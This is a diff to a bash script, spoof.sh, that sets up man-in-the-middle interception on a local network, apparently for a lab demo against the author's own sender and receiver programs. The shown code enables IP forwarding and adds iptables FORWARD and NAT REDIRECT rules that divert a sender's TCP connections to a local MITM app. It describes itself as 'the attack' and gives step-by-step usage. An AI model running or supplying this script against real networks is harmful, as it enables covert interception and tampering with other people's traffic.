@@ -10,9 +10,13 @@
 # everything automatically.
 #
 # Usage:
-#   sudo ./spoof.sh <iface> <sender_ip> <receiver_ip> [port]
+#   sudo ./spoof.sh <iface> <sender_ip> <receiver_ip> [receiver_port] [listen_port]
 # Example:
 #   sudo ./spoof.sh wlo1 10.156.170.31 10.156.170.176 12348
+#
+# The sender dials the RECEIVER at <receiver_port>; iptables redirects those
+# connections into the MITM app at <listen_port> (default: same as the receiver
+# port). The MITM app must bind the listen port.
 #
 # Then, in ANOTHER terminal, run the MITM app:
 #   ./run.sh mitm                                  # the GUI
@@ -21,22 +25,24 @@
 # =============================================================================
 set -u
 
-IFACE="${1:-}"; SENDER="${2:-}"; RECEIVER="${3:-}"; PORT="${4:-12348}"
+IFACE="${1:-}"; SENDER="${2:-}"; RECEIVER="${3:-}"
+PORT_R="${4:-12348}"          # port the SENDER dials on the receiver
+PORT_L="${5:-$PORT_R}"        # port the MITM app listens on (redirect target)
 
 if [ -z "$IFACE" ] || [ -z "$SENDER" ] || [ -z "$RECEIVER" ]; then
-  echo "usage: sudo $0 <iface> <sender_ip> <receiver_ip> [port]"
+  echo "usage: sudo $0 <iface> <sender_ip> <receiver_ip> [receiver_port] [listen_port]"
   echo "example: sudo $0 wlo1 10.156.170.31 10.156.170.176 12348"
   exit 1
 fi
 if [ "$(id -u)" -ne 0 ]; then
-  echo "run me with sudo, e.g.  sudo $0 $IFACE $SENDER $RECEIVER $PORT"
+  echo "run me with sudo, e.g.  sudo $0 $IFACE $SENDER $RECEIVER $PORT_R $PORT_L"
   exit 1
 fi
 
 cleanup() {
   echo
   echo "[*] restoring the network ..."
-  iptables -t nat -D PREROUTING -i "$IFACE" -p tcp --dport "$PORT" -j REDIRECT --to-port "$PORT" 2>/dev/null
+  iptables -t nat -D PREROUTING -i "$IFACE" -p tcp --dport "$PORT_R" -j REDIRECT --to-port "$PORT_L" 2>/dev/null
   iptables -D FORWARD -i "$IFACE" -o "$IFACE" -j ACCEPT 2>/dev/null
   sysctl -w net.ipv4.ip_forward=0 >/dev/null 2>&1
   systemctl restart NetworkManager 2>/dev/null
@@ -50,8 +56,8 @@ sysctl -w net.ipv4.ip_forward=1 >/dev/null
 echo "[*] FORWARD ACCEPT on $IFACE (Docker-safe)"
 iptables -I FORWARD -i "$IFACE" -o "$IFACE" -j ACCEPT
 
-echo "[*] REDIRECT tcp/$PORT -> local MITM app"
-iptables -t nat -A PREROUTING -i "$IFACE" -p tcp --dport "$PORT" -j REDIRECT --to-port "$PORT"
+echo "[*] REDIRECT tcp/$PORT_R -> local port $PORT_L (MITM app)"
+iptables -t nat -A PREROUTING -i "$IFACE" -p tcp --dport "$PORT_R" -j REDIRECT --to-port "$PORT_L"
 
 if command -v conntrack >/dev/null 2>&1; then
   conntrack -F >/dev/null 2>&1 && echo "[*] conntrack flushed (old flows re-evaluated)"
@@ -70,9 +76,11 @@ echo
 echo "============================================================"
 echo "  Now, in ANOTHER terminal, start the MITM app:"
 echo "     cd $(pwd) && ./run.sh mitm        # GUI"
-echo "     # or:  python3 live_mitm.py --receiver $RECEIVER"
-echo "  On the SENDER, set Receiver IP = $RECEIVER (the REAL receiver),"
-echo "  then Stop→Start the sender so a fresh connection hits the redirect."
+echo "     # or:  python3 live_mitm.py --receiver $RECEIVER --listen $PORT_L --receiver-port $PORT_R"
+echo "  In the GUI use listen port $PORT_L and receiver port $PORT_R."
+echo "  On the SENDER, set Receiver IP = $RECEIVER (the REAL receiver)"
+echo "  and port = $PORT_R, then Stop→Start the sender so a fresh"
+echo "  connection hits the redirect."
 echo "  Press Ctrl+C here to STOP the attack and restore the network."
 echo "============================================================"
 echo
